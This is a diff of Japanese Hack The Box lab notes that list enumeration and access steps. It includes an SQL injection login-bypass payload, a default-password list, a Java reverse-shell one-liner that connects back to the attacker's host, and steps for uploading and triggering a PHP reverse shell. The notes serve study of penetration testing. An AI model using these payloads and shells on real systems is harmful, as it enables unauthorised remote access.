@@ -21,25 +21,25 @@ nmap -sV -sC -Pn xxx.htb
 
 ## Access
 
-FTPに繋いでみる。
+### FTPに繋いでみる。
 
 ```text
 ┌──(kali㉿kali)-[~/htb/Crocodile]
 └─$ ftp crocodile.htb                                                         
 ```
 
-MySQLに繋いでみる。
+### MySQLに繋いでみる。
 ```text
 $mysql -u root -h 10.129.182.210
 ```
 
-RemoteDesctopに繋いでみる。
+### RemoteDesctopに繋いでみる。
 ```text
 ┌─[htb-meruneru@htb-4ygdk8b8dx]─[~]
 └──╼ $xfreerdp /v:10.129.185.113 /cert:ignore /u:Administrator
 ```
 
-SMBに繋いでみる。
+### SMBに繋いでみる。
 ```text
 ┌─[htb-meruneru@htb-4ygdk8b8dx]─[~]
 └──╼ $smbclient -L 10.129.185.108 
@@ -71,7 +71,7 @@ smb: \>
 
 ```
 
-#impacket というpythonライブラリでWindowsにアクセスすることもできることもある。
+### #impacket というpythonライブラリでWindowsにアクセスすることもできることもある。
 
 ```text
 ┌──(kali㉿kali)-[~/tool/impacket]
@@ -79,13 +79,13 @@ smb: \>
                                                        
 ```
 
-ブラウザにログインして、ログイン画面でSQL Injectionしてみる。
+### ブラウザにログインして、ログイン画面でSQL Injectionしてみる。
 ```text
 username: admin '#
 password: tekitou
 ```
 
-ブラウザにログインして、それっぽいID/PWで試し見る
+### ブラウザにログインして、それっぽいID/PWで試し見る
 ```text
 admin:admin
 guest:guest
@@ -108,7 +108,12 @@ qwerty123
 1234567890
 ```
 
-Reverse shellを試してみる。
+### ソフトバージョンをもとに、github等で脆弱性まとめがないか
+
+### mfsconsole関連で攻撃方法がないか調べてみる。
+
+## Foothold
+### Reverse shellを試してみる。
 ローカルマシン側で #netcat でリッスンさせる。
 ```text
 //ローカルマシン
@@ -124,8 +129,22 @@ String cmd="/bin/bash";
 Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
 ```
 
-ソフトバージョンをもとに、github等で脆弱性まとめがないか探してみる。
-ついでに、mfsconsole関連で攻撃方法がないか調べてみる。
+
+### phpのリバースシェル
+```/usr/share/webshells/php/php-reverse-shell.php```にあるファイルを使う。
+
+上記ファイルのIP/portを自身のIPと適当なポートにして
+アップロードする。
+
+Attacker側でncを使ってリッスンしておいて、下記URLにアクセスして、
+リバースシェルを取ることができる。
+```http://10.129.41.80/uploads/php-reverse-shell.php```
+
+### 使いやすいシェル
+
+```
+python3 -c'import pty;pty.spawn("/bin/bash")'
+```
 
 ## 管理者権限を取得
 
